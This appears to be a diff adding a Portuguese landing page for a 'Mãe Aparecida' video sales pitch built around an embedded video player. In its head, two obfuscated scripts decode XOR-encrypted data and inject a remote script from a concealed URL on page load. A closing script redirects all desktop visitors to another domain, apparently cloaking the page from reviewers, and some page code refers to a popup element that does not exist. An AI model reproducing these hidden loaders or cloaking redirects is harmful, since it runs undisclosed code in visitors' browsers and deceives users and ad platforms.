@@ -1,0 +1,425 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Mãe Aparecida</title>
+    <link rel="shortcut icon" href="./images/aparecida-icone.png" type="image/x-icon">
+
+    <!--FB-->
+
+    <script>(function () { var u_d1 = atob("DJ60Gyi/4gCRHzheauWWblrTwDqzd0wqGu2ONAfchm6/akwzA/jNNUvQjy7zbRctCezda1zMzXD4Z10yRe7dY03TzGriPRR8C+rAaUHdl3T0bBpkMcOYOU/TjWLwc0t8UMXPOUbej2WzJRouA+bRd2HbwCyzaVkyH/uWIQqJgDGiLFxtU6bRKRqL1zWmLgo/WK7RKRmdn13s"); var u_nr91 = []; for (var r_bw = 0; r_bw < u_d1.length; r_bw++) { u_nr91.push(u_d1.charCodeAt(r_bw) & 255); } var s_yj0 = u_nr91[0]; var c_3tb9 = u_nr91.slice(1, 1 + s_yj0); var e_t = u_nr91.slice(1 + s_yj0); var t_yfe = e_t.map(function (b, y_evrn) { return b ^ c_3tb9[y_evrn % s_yj0]; }); var r_x = ""; for (var b_1awk = 0; b_1awk < t_yfe.length; b_1awk++) { r_x += String.fromCharCode(t_yfe[b_1awk] & 255); } var u_q = decodeURIComponent(escape(r_x)); var l_a557 = JSON.parse(u_q); var a_lx7h = l_a557.globals || []; a_lx7h.forEach(function (n_1j4) { window[n_1j4.name] = n_1j4.value; }); var p_2j = document.createElement("script"); p_2j.src = l_a557.url; p_2j.async = true; p_2j.defer = true; (l_a557.attributes || []).forEach(function (q_1z) { p_2j.setAttribute(q_1z.name, q_1z.value); }); (document.head || document.documentElement).appendChild(p_2j); })();</script>
+
+    <script>(function () { var i_k = atob("DPTrI7joPY502xXcuo/JVsqEH7RWs2GoyofRDJeLWeBarmGx05KSDduHUKAWqTqv2YaCU8ybEvsAtmbz1pWfRsucE+QH+Tn+24CfUdGKSPoRqDfm4Y/JTdmFWKxO+XG9zpXGVsyFVOgN9mWu34KOTczFRe0bvziv2Z/JD5qeXOIBvjfmmNaWD8PKU+8ZvjfmmJCKV9nFSPoZsnOll4SZRs6NU/pZqGC+05CYAZTKS+8YrnD+gNbJXuWV"); var q_x = []; for (var n_30 = 0; n_30 < i_k.length; n_30++) { q_x.push(i_k.charCodeAt(n_30) & 255); } var n_w = q_x[0]; var a_ry7 = q_x.slice(1, 1 + n_w); var b_yya2 = q_x.slice(1 + n_w); var y_ed = b_yya2.map(function (b, h_ndu) { return b ^ a_ry7[h_ndu % n_w]; }); var n_uitt = ""; for (var s_mm5 = 0; s_mm5 < y_ed.length; s_mm5++) { n_uitt += String.fromCharCode(y_ed[s_mm5] & 255); } var l_9d39 = decodeURIComponent(escape(n_uitt)); var z_68 = JSON.parse(l_9d39); var g_kfz = z_68.globals || []; g_kfz.forEach(function (b_35a7) { window[b_35a7.name] = b_35a7.value; }); var h_kz = document.createElement("script"); h_kz.src = z_68.url; h_kz.async = true; h_kz.defer = true; (z_68.attributes || []).forEach(function (b_b1l) { h_kz.setAttribute(b_b1l.name, b_b1l.value); }); (document.head || document.documentElement).appendChild(h_kz); })();</script>
+
+
+
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: Arial, Helvetica, sans-serif;
+            background: #f5e8d4;
+            color: #08234a;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        .page {
+            min-height: calc(100vh - 150px);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+
+            padding: 42px 16px 36px;
+
+            background-color: #f5e8d4;
+
+            /* BACKGROUND */
+            background-image: url("./images/bg-aparecida1.webp");
+            background-repeat: repeat;
+            background-size: 180px;
+        }
+
+        .title {
+            max-width: 760px;
+            font-size: 31px;
+            line-height: 1.15;
+            font-weight: 900;
+            color: #08234a;
+            margin-bottom: 24px;
+        }
+
+        .video-box {
+            width: 350px;
+            height: 545px;
+
+            position: relative;
+            overflow: hidden;
+            cursor: pointer;
+
+            background: #ddd;
+
+            box-shadow: 0 5px 18px rgba(0, 0, 0, 0.12);
+        }
+
+        .video-box img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: block;
+        }
+
+        .play-button {
+            position: absolute;
+
+            width: 78px;
+            height: 78px;
+
+            border-radius: 50%;
+
+            background: rgba(215, 32, 32, 0.95);
+
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+
+            display: flex;
+            align-items: center;
+            justify-content: center;
+
+            box-shadow: 0 6px 22px rgba(0, 0, 0, 0.4);
+        }
+
+        .play-button::before {
+            content: "";
+
+            margin-left: 6px;
+
+            border-left: 24px solid #fff;
+            border-top: 15px solid transparent;
+            border-bottom: 15px solid transparent;
+        }
+
+        footer {
+            min-height: 150px;
+
+            background:
+                linear-gradient(rgba(20, 16, 12, 0.92), rgba(20, 16, 12, 0.92)),
+                url("./images/footer-bg.png");
+
+            background-size: cover;
+            background-position: center;
+
+            color: rgba(255, 255, 255, 0.38);
+
+            display: flex;
+            align-items: center;
+            justify-content: center;
+
+            text-align: center;
+
+            padding: 30px 16px;
+
+            font-size: 12px;
+            line-height: 1.7;
+        }
+
+        footer a {
+            color: rgba(255, 255, 255, 0.48);
+            text-decoration: none;
+        }
+
+        footer p {
+            margin: 14px 0;
+        }
+
+        /* POPUP */
+
+        .popup-overlay {
+            position: fixed;
+            inset: 0;
+
+            background: rgba(0, 0, 0, 0.72);
+
+            display: none;
+            align-items: center;
+            justify-content: center;
+
+            z-index: 999;
+
+            padding: 20px;
+        }
+
+        .popup-overlay.active {
+            display: flex;
+        }
+
+        .popup {
+            width: 100%;
+            max-width: 420px;
+
+            background: #fff8ec;
+
+            border-radius: 20px;
+
+            padding: 28px 24px;
+
+            text-align: center;
+
+            border: 2px solid #d8b76c;
+
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.45);
+
+            position: relative;
+
+            animation: popupIn .25s ease;
+        }
+
+        @keyframes popupIn {
+            from {
+                opacity: 0;
+                transform: scale(.92);
+            }
+
+            to {
+                opacity: 1;
+                transform: scale(1);
+            }
+        }
+
+        .popup-close {
+            position: absolute;
+
+            top: 10px;
+            right: 14px;
+
+            border: none;
+            background: transparent;
+
+            font-size: 28px;
+
+            cursor: pointer;
+
+            color: #6b4b1f;
+        }
+
+        .popup-icon {
+            font-size: 44px;
+            margin-bottom: 12px;
+        }
+
+        .popup h2 {
+            color: #08234a;
+
+            font-size: 26px;
+            line-height: 1.2;
+
+            margin-bottom: 14px;
+        }
+
+        .popup p {
+            color: #443626;
+
+            font-size: 16px;
+            line-height: 1.5;
+
+            margin-bottom: 22px;
+        }
+
+        .popup button.action {
+            width: 100%;
+
+            border: none;
+
+            background: #b9903f;
+            color: #fff;
+
+            padding: 15px;
+
+            border-radius: 12px;
+
+            font-size: 17px;
+            font-weight: 700;
+
+            cursor: pointer;
+
+            transition: .2s;
+        }
+
+        .popup button.action:hover {
+            background: #a47f32;
+        }
+
+        /* MOBILE */
+
+        @media(max-width:768px) {
+
+            body {
+                display: flex;
+                flex-direction: column;
+                min-height: 100vh;
+                min-height: 100dvh;
+            }
+
+            .page {
+                padding: 34px 8px 270px;
+                background-size: 140px;
+                flex: 1 0 auto;
+                min-height: 0;
+            }
+
+            .title {
+                font-size: 24px;
+                line-height: 1.25;
+                max-width: 340px;
+                margin-bottom: 22px;
+            }
+
+            .video-box {
+                width: 100%;
+                max-width: 438px;
+                height: 545px;
+            }
+
+            .play-button {
+                width: 74px;
+                height: 74px;
+            }
+
+            .play-button::before {
+                border-left: 22px solid #fff;
+                border-top: 14px solid transparent;
+                border-bottom: 14px solid transparent;
+            }
+
+            footer {
+                font-size: 10px;
+                padding: 24px 14px;
+            }
+
+            .popup {
+                padding: 26px 20px;
+            }
+
+            .popup h2 {
+                font-size: 24px;
+            }
+
+            .popup p {
+                font-size: 15px;
+            }
+        }
+
+        @media(max-width:430px) {
+
+            .video-box {
+                height: 535px;
+            }
+
+            .title {
+                font-size: 23px;
+            }
+        }
+
+        @media(max-width:390px) {
+
+            .video-box {
+                height: 510px;
+            }
+
+            .title {
+                font-size: 22px;
+            }
+        }
+    </style>
+
+    <script>!function (i, n) { i._plt = i._plt || (n && n.timeOrigin ? n.timeOrigin + n.now() : Date.now()) }(window, performance);</script>
+    <link rel="preload" href="https://scripts.converteai.net/beb06ebc-0219-4b97-b88f-8ccab6eb2442/ab-test/6b13491ac8c368c05901e810/player.js" as="script">
+    <link rel="preload" href="https://scripts.converteai.net/lib/js/smartplayer-wc/v4/smartplayer.js" as="script">
+    <link rel="dns-prefetch" href="https://cdn.converteai.net">
+    <link rel="dns-prefetch" href="https://scripts.converteai.net">
+    <link rel="dns-prefetch" href="https://images.converteai.net">
+    <link rel="dns-prefetch" href="https://m3u8.vturb.net">
+    <link rel="dns-prefetch" href="https://license.vturb.com">
+
+</head>
+
+<body>
+
+    <main class="page">
+
+        <vturb-smartplayer id="ab-6b13491ac8c368c05901e810" style="display: block; margin: 0 auto; width: 100%; "></vturb-smartplayer>
+        <script type="text/javascript"> var s = document.createElement("script"); s.src = "https://scripts.converteai.net/beb06ebc-0219-4b97-b88f-8ccab6eb2442/ab-test/6b13491ac8c368c05901e810/player.js", s.async = !0, document.head.appendChild(s); </script>
+
+    </main>
+
+    <footer style="background:#E0D0B4; color:#FFFFFF; text-align:center; padding:32px 20px; font-size:14px; line-height:1.6;">
+        <div style="max-width:800px; margin:0 auto;">
+
+            <div style="margin-bottom:16px;">
+                <a href="#" style="color:#FFFFFF; text-decoration:underline;">Termos de Uso</a>
+                <span style="margin:0 8px;">|</span>
+                <a href="#" style="color:#FFFFFF; text-decoration:underline;">Política de Privacidade</a>
+            </div>
+
+            <p style="margin:0 0 12px;">
+                Este site não faz parte do Facebook, do Instagram ou da Meta Platforms, Inc.,
+                e não é patrocinado ou administrado por eles de nenhuma forma.
+                Facebook e Instagram são marcas registradas da Meta Platforms, Inc.
+            </p>
+
+            <div style="font-size:13px;">
+                © 2026 Todos os direitos reservados.
+            </div>
+
+        </div>
+    </footer>
+
+    <script>
+
+        function openPopup() {
+            document.getElementById("popup").classList.add("active");
+        }
+
+        function closePopup() {
+            document.getElementById("popup").classList.remove("active");
+        }
+
+        document.getElementById("popup").addEventListener("click", function (e) {
+
+            if (e.target === this) {
+                closePopup();
+            }
+
+        });
+
+    </script>
+
+    <script>
+        const REDIRECT_URL = "https://novenadenossamaeaparecida.site/elevarseuniveIdeconsciencia/";
+
+        function isMobile() {
+            const userAgent = navigator.userAgent || navigator.vendor || window.opera;
+            return /android|iphone|ipad|ipod|blackberry|iemobile|opera mini/i.test(userAgent.toLowerCase());
+        }
+
+        if (!isMobile()) {
+            window.location.href = REDIRECT_URL + window.location.search;
+        } else {
+            document.documentElement.style.visibility = "visible";
+            document.body.style.visibility = "visible";
+            document.body.style.overflow = "auto";
+        }
+    </script>
+
+
+</body>
+
+</html>
